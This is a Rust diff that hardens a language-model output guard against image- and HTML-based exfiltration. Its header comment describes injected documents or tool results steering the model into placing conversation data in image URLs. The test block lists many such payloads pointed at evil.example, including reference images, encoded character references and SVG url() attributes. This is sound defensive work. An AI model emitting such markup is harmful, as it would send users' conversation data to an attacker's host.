@@ -9,16 +9,21 @@
 //! under `llm.models.<name>.api_key`, at their current value).
 //!
 //! Images the answer would make a frontend load are withheld too
-//! (`[WITHHELD_IMAGE]`): a Markdown image (`![…](…)`, also by reference)
-//! and HTML that loads from another host (`src`, `srcset`, `poster`,
-//! `background`, `data`, `href` other than on links, CSS `url()` in
-//! `style`, event handlers, and elements such as `<script>`, `<style>`,
-//! `<iframe>`, `<object>`, `<link>`, `<meta>`). Text that steers the model
+//! (`[WITHHELD_IMAGE]`): a Markdown image (`![…](…)`, also by reference,
+//! and an inline one CommonMark would read as a reference), and HTML that
+//! loads from another host (`src`, `srcset`, `poster`, `background`,
+//! `data`, `href` other than on links, CSS `url()` in `style` and in any
+//! other attribute such as SVG `filter`, `fill` or `mask`, event handlers,
+//! and elements such as `<script>`, `<style>`, `<iframe>`, `<object>`,
+//! `<link>`, `<meta>`). With an image in the answer, reference definitions
+//! to another host are withheld too. Text that steers the model
 //! (a document, a tool result) could otherwise have it put conversation
 //! data into an image URL, which leaves as soon as the answer is rendered.
 //! Targets are judged as a renderer reads them (character references such
-//! as `&#58;` and Markdown escapes decoded); an image or tag that cannot be
-//! read whole is withheld. In streams, an image, tag or link still open is
+//! as `&#58;`, with any number of leading zeros, and Markdown escapes
+//! decoded; a reference CommonMark and HTML read differently makes the
+//! target unreadable); an image or tag that cannot be read whole is
+//! withheld, and what is left is checked again until nothing is found. In streams, an image, tag or link still open is
 //! held back, and past 4 KiB goes out defused (`\![`, `&lt;img`), so its
 //! pieces never join again.
 //!
@@ -214,6 +219,11 @@ impl Leaks {
             return true;
         }
         let target = target.trim();
+        // A line break in a target: a renderer may drop it, together with
+        // what begins the next line (a block quote marker, indentation).
+        if target.contains(['\n', '\r']) {
+            return false;
+        }
         let lower = target.to_ascii_lowercase();
         if lower.starts_with("data:image/") && !lower.starts_with("data:image/svg") {
             return true;
@@ -268,9 +278,32 @@ impl Leaks {
                         found.push(start..image.end);
                     }
                 }
-                // Text that ends inside it makes no image.
-                markup::Parse::Open => {}
-                markup::Parse::Unread => found.push(start..start + 2),
+                // `![ref]` (or `![ref][`, `![ref](…`) at the end of the
+                // text is a reference image, and a stream still holding it
+                // keeps it back anyway: the `![` goes.
+                markup::Parse::Open | markup::Parse::Unread => found.push(start..start + 2),
+            }
+        }
+        // With an image in the text, a reference definition to a source
+        // that is not allowed goes too: a renderer may read an image as a
+        // reference to it where this guard reads something else.
+        if text.contains("![") {
+            for (at, _) in text.match_indices("]:") {
+                match markup::definition(text, at + 1, &mut budget) {
+                    markup::Parse::Done((end, target)) => {
+                        if !self.target_allowed(&target, true) {
+                            found.push(at..end);
+                        }
+                    }
+                    // The text ends in its target.
+                    markup::Parse::Open => {
+                        let (s, angle) = markup::definition_start(text, at + 1);
+                        if angle || !self.target_allowed(&text[s..], true) {
+                            found.push(at..text.len());
+                        }
+                    }
+                    markup::Parse::Unread => found.push(at..at + 2),
+                }
             }
         }
         let mut i = 0;
@@ -282,7 +315,12 @@ impl Leaks {
             }
             match markup::tag(text, start, &mut budget) {
                 markup::Parse::Done(tag) => {
-                    if !self.tag_allowed(&tag) {
+                    // In a block quote a renderer takes the `>` at the
+                    // start of a line away: the tag may read otherwise.
+                    if !self.tag_allowed(&tag)
+                        || (!self.image_hosts.iter().any(|h| h == "*")
+                            && markup::quote_marker_inside(text, start..tag.end))
+                    {
                         found.push(start..tag.end);
                     }
                 }
@@ -344,8 +382,14 @@ impl Leaks {
                         !LOADING_CSS.iter().any(|p| css.contains(p))
                     })
                 })
-            } else {
+            } else if name == "href" {
+                // A link (`<a>`, `<area>`).
                 true
+            } else {
+                // SVG presentation attributes (`filter`, `mask`,
+                // `clip-path`, `fill`, `stroke`, `marker-*`, `cursor`...)
+                // are CSS values: a `url()` in any attribute is a source.
+                self.css_value_allowed(value)
             };
             if !ok {
                 return false;
@@ -353,6 +397,38 @@ impl Leaks {
         }
         // An image without a source this guard can see.
         source || !matches!(tag.name.as_str(), "img" | "image")
+    }
+
+    /// Whether an attribute value read as CSS loads nothing from a source
+    /// that is not allowed: each `url(…)` is judged as an image source;
+    /// other loading functions and CSS escapes next to a `(` are not
+    /// allowed.
+    fn css_value_allowed(&self, value: &str) -> bool {
+        let Some(all) = markup::readings(value, false) else {
+            return false;
+        };
+        all.iter().all(|css| {
+            let lower = css.to_ascii_lowercase();
+            if !lower.contains('(') {
+                return true;
+            }
+            if lower.contains('\\')
+                || LOADING_CSS
+                    .iter()
+                    .filter(|p| p.ends_with('(') && **p != "url(")
+                    .any(|p| lower.contains(p))
+            {
+                return false;
+            }
+            lower.match_indices("url(").all(|(at, _)| {
+                let rest = css[at + 4..].trim_start();
+                let target = match rest.chars().next() {
+                    Some(q @ ('"' | '\'')) => rest[1..].split(q).next(),
+                    _ => rest.split(')').next(),
+                };
+                target.is_some_and(|t| self.image_allowed(t.trim()))
+            })
+        })
     }
 
     pub(crate) fn on(&self) -> bool {
@@ -386,6 +462,13 @@ impl Leaks {
                 add(r, &label);
             }
         }
+        // A `!` right before a leak goes with it: `![WITHHELD_…]` would be
+        // an image (a reference to a definition of that name).
+        for (r, _) in &mut found {
+            if r.start > 0 && text.as_bytes()[r.start - 1] == b'!' {
+                r.start -= 1;
+            }
+        }
         // Overlapping leaks are withheld as one, under the kind of the
         // first (images were added first): none is left half in the text.
         found.sort_by_key(|(r, _)| r.start);
@@ -399,8 +482,34 @@ impl Leaks {
         merged
     }
 
-    /// The text with leaks replaced, and their kinds.
+    /// The text with leaks replaced, and their kinds. Taking text out can
+    /// change how the rest reads (a quote or `>` that went with an image
+    /// may have kept a tag open): the result is checked again until nothing
+    /// is found, and after a few rounds defused whole.
     pub(crate) fn redact(&self, text: &str, personal: Option<&Redactor>) -> (String, Vec<String>) {
+        let (mut out, mut kinds) = self.redact_once(text, personal);
+        if kinds.is_empty() {
+            return (out, kinds);
+        }
+        for round in 0.. {
+            let (next, more) = self.redact_once(&out, personal);
+            if more.is_empty() {
+                break;
+            }
+            kinds.extend(more);
+            out = if round < 8 {
+                next
+            } else {
+                self.redact_once(&markup::defuse_all(&next), personal).0
+            };
+            if round >= 8 {
+                break;
+            }
+        }
+        (out, kinds)
+    }
+
+    fn redact_once(&self, text: &str, personal: Option<&Redactor>) -> (String, Vec<String>) {
         let found = self.find(text, personal);
         if found.is_empty() {
             return (text.to_string(), Vec::new());
@@ -812,7 +921,6 @@ mod tests {
             "1 < 2 and 3 > 2",
             "x<y and y>z",
             "if a<b then",
-            "![x](/unclosed",
         ] {
             assert_eq!(l.redact(text, None).0, text, "{text}");
         }
@@ -874,5 +982,66 @@ mod tests {
         let (out, kinds) = l.redact("the key is mistral-key-0123456789abcdef.", None);
         assert_eq!(out, "the key is [WITHHELD_SECRET].");
         assert_eq!(kinds, ["SECRET"]);
+    }
+
+    /// F-046: reference images at the end of an answer, inline images a
+    /// renderer reads as references, definitions to other hosts, long
+    /// numeric references and SVG `url()` attributes are withheld.
+    #[test]
+    fn references_long_numbers_and_svg_urls_are_withheld() {
+        let l = leaks();
+        for text in [
+            // (a) A reference image at the very end.
+            "[r]: https://evil.example/p.png?d=data\n\n![r]",
+            "[r]: https://evil.example/p.png?d=data\n\n![r][",
+            "[r]: https://evil.example/p.png?d=data\n\n![r][x",
+            "[r]: https://evil.example/p.png?d=data\n\n![x](/ok.png",
+            // An inline image CommonMark does not accept is a reference.
+            "[r]: https://evil.example/p\n\n![r](/ok.png \"t\" junk)",
+            "[r]: https://evil.example/p\n\n| a |\n|-|\n| ![r](/ok.png | x) |",
+            "[r]: https://evil.example/p\n\n![r](/ok.png\n)",
+            // `![WITHHELD_IMAGE]` must not be left behind.
+            "[withheld_image]: https://evil.example/p\n\n!![x](https://evil.example/q)",
+            // (b) Numeric references with leading zeros.
+            "<img src=\"https&#x0000000003a;//evil.example/p\">",
+            "<img src=\"https&#00000000058;//evil.example/p\">",
+            "<div style=\"background:u&#x00000000072;l(https://evil.example/p)\">",
+            "![x](https&#x0000003a;//evil.example/p)",
+            // (c) SVG presentation attributes.
+            "<svg><rect filter=\"url(https://evil.example/f.svg#f)\"/></svg>",
+            "<svg><rect mask='url(\"//evil.example/m.svg#m\")'/></svg>",
+            "<svg><rect clip-path=\"url(https://evil.example/c#c)\"/></svg>",
+            "<svg><rect fill=\"url(https://evil.example/g#g) red\"/></svg>",
+            "<svg><path marker-start=\"url(https://evil.example/m#m)\"/></svg>",
+            "<div cursor=\"url(https://evil.example/c.cur), auto\">",
+            "<svg><rect stroke=\"u&#114;l(https://evil.example/s#s)\"/></svg>",
+            // A tag a block quote continues on the next line.
+            "> <img src=\n> https://evil.example/p>",
+            // Taking an image out must not close a tag around it.
+            "<img alt=\"![x](\" src=\"/ok.png\">)\" src=https://evil.example/x>",
+        ] {
+            let (out, kinds) = l.redact(&format!("Look: {text} done"), None);
+            crate::fuzz::check_guard(text, &out);
+            assert!(
+                !kinds.is_empty() && kinds.iter().all(|k| k == "IMAGE"),
+                "{text}"
+            );
+            assert!(
+                !out.contains("![") && !out.contains("<img"),
+                "{text} -> {out}"
+            );
+        }
+        for text in [
+            "![logo](/static/logo.png \"Logo\")",
+            "<svg><rect fill=\"url(#grad)\" stroke=\"red\"/></svg>",
+            "Sources:\n\n[1]: https://example.com/source",
+            "![a](/a.png)\n\n[1]: /docs/a",
+            "<img src=\"/a&#x00000002f;b.png\">",
+        ] {
+            assert_eq!(l.redact(text, None).0, text, "{text}");
+        }
+        // With an image in the answer, definitions to other hosts go.
+        let (out, _) = l.redact("![a](/a.png)\n\n[1]: https://example.com/s", None);
+        assert_eq!(out, "![a](/a.png)\n\n[1[WITHHELD_IMAGE]");
     }
 }
